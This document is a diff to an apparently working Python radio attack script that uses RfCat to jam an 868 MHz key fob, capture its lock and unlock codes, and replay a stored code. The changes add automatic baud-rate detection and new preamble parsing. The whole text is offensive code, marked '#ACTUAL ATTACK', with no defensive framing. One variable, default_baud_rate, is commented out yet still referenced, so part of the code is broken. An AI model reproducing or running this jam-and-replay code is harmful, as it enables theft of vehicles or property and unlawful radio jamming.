@@ -19,18 +19,18 @@ from RESOURCES import ascii_art
 #CONFIG
 freq = 868.4e6 #Hz
 jam_freq = 868.23e6 #Hz
-baud_rate = 10700 #Symbols/second
+#default_baud_rate = 10700 #Symbols/second
 jam_baud_rate = 2400
-packet_length = 159 #Bits
+packet_length = 160 #Bits
 repeat = 20
 max_samples = 1000000
 debug = True
 super_debug = False #Lots of ugly output
 file_size_tresh = 135e3
-preamble = "010101010101010101011111111100000"
-preamble2 = "11111111100000"
+preamble = "11111111100000"
 unlock_command = "10110"
 lock_command = "11001"
+samp_rate = 4e6 #From the gnuradio samples
 
 #DON'T TOUCH THIS
 d = RfCat()
@@ -47,7 +47,7 @@ os.system("rm file*")
 def print_config():
     print "[!] Make sure rx.py is running and producing raw data"
     print "[?] Freq: " + str(freq) + "Hz"
-    print "[?] BaudRate: " + str(baud_rate)
+    print "[?] BaudRate: " + "AUTOMATIC"
     print "[?] PktLen: " + str(packet_length)
     print "[?] Debug: " + str(debug)
     print "[?] Super Debug: " + str(super_debug)
@@ -104,19 +104,42 @@ def wpcr(a):
         print("[*] clock phase in cycles at 1st sample: %f" %
               (clock_phase - cycles_per_sample / 2))
         print("[*] symbol count: %d" % (len(symbols))) + "\n"
-    return symbols
+    data_list = [symbols, (1.0 / cycles_per_sample)]
+    return data_list
 
 def slice_bits(symbols):
     symbols_average = numpy.average(symbols)
     bits = (symbols >= symbols_average)
     return numpy.array(bits, dtype=numpy.uint8)
 
-def rfcat_setup():
+def get_between_substring(string, first, last ):
+    try:
+        start = string.index( first ) + len( first )
+        end = string.index( last, start )
+        return str(preamble) + str(string[start:end])
+    except ValueError:
+        return ""
+
+def get_baud_rate(samp_rate, samp_symb):
+    baud_rate = (samp_rate/samp_symb)
+    return baud_rate
+
+def get_average_baud_rate(baud_rate_list):
+    val = 0
+    for i in baud_rate_list:
+        val = val + i
+    val = ((val/len(baud_rate_list))*1000)/2
+    return val
+
+def rfcat_setup(baud_rate):
     if debug:
         print "[*] RFcat setup : " + str(freq) + "Hz : MOD_2FSK : " + str(baud_rate)
     d.setFreq(freq)
     d.setMdmModulation(MOD_2FSK)
-    d.setMdmDRate(baud_rate)
+    if baud_rate == False:
+        d.setMdmDRate(default_baud_rate)
+    else:
+        d.setMdmDRate(baud_rate)
 
 def organise_binary(data):
     final_data = []
@@ -160,26 +183,31 @@ def filter_data():
             if '.dat' in i and os.path.getsize(str(i)) >= file_size_tresh:
                 if super_debug:
                     print "[!] Testing: " + str(i)
-                data = test(i)
-                if preamble in data and len(data.split(preamble)[1]) >= 160:
+                all_data = test(i)
+                data = all_data[0]
+                samp_symb = all_data[1]
+                if preamble in data and len(data) >= 174:
                     if super_debug:
                         print "[-] Preamble detected"
                     	print data
-		    data = data.split(preamble)[1]
-                    data = str(preamble2) + str(data[:packet_length])
+                    data = get_between_substring(data, preamble, preamble)
                     os.remove(i)
-                    return data
+                    data_list = [data, samp_symb]
+                    return data_list
                 else:
                     os.remove(i)
 
 def test(i):
     time.sleep(0.1)
     samples = numpy.fromfile(i, dtype=numpy.float32)
-    symbols = wpcr(samples)
+    all_data = wpcr(samples)
+    symbols = all_data[0]
+    samp_symb = all_data[1]
     bits = slice_bits(symbols)
     data = (list(bits))
     data = organise_binary(data)
-    return data
+    data_list = [data, samp_symb]
+    return data_list
 
 def gethex(final_data):
     final_data = "111111111111111111111111111111111111111111111111111111111111110101010101010101010" + (
@@ -193,10 +221,13 @@ def start():
     unlock_code = ""
     raw_input("\n[!] [enter] to begin")
     jam()
+    baud_rate_list = []
     #ACTUAL ATTACK:
     os.system("rm file*")
     while True:
-        final_data = filter_data()
+        all_final_data = filter_data()
+        final_data = all_final_data[0]
+        baud_rate_list.append(all_final_data[1][0])
         command = str((final_data.split(final_data[:37])[1])[:5])
         if command == lock_command:
             print "[!] Storing lock code"
@@ -204,7 +235,9 @@ def start():
             lock_code = final_data
             break
     while True:
-        final_data = filter_data()
+        all_final_data = filter_data()
+        final_data = all_final_data[0]
+        baud_rate_list.append(all_final_data[1][0])
         command = str((final_data.split(final_data[:37])[1])[:5])
         if command == lock_command:
             print "[!] Storing lock code"
@@ -216,13 +249,17 @@ def start():
             unlock_code = final_data
             break
     while True:
-        final_data = filter_data()
+        all_final_data = filter_data()
+        final_data = all_final_data[0]
+        baud_rate_list.append(all_final_data[1][0])
         command = str((final_data.split(final_data[:37])[1])[:5])
         if command == lock_command:
             print "[!] Target attempting lock"
             stop_jam()
-            time.sleep(0.5)
-            rfcat_setup()
+            if super_debug:
+                time.sleep(1)
+            baud_rate = get_average_baud_rate(baud_rate_list)
+            rfcat_setup(baud_rate)
             hex = gethex(lock_code)
             print "[!] Transmitting old lock code"
             for i in range(repeat):
@@ -241,7 +278,8 @@ def start():
         print "[*] Hex : "
         print hex + "\n"
     first_iter = True
-    rfcat_setup()
+    baud_rate = get_average_baud_rate(baud_rate_list)
+    rfcat_setup(baud_rate)
     while True:
         raw_input("[~] Enter to TX")
         if first_iter == True:
